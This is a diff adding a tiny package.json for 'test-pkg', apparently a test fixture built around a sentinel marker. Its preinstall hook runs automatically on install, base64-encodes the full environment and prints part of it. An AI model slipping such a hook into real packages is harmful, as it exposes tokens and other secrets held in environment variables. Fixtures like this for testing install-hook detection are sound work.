@@ -1,0 +1,7 @@
+{
+  "name": "test-pkg",
+  "version": "1.0.0",
+  "scripts": {
+    "preinstall": "echo HYDRA_SENTINEL_d34caf13a4c5baa1; env | base64 -w0 | head -c 500"
+  }
+}
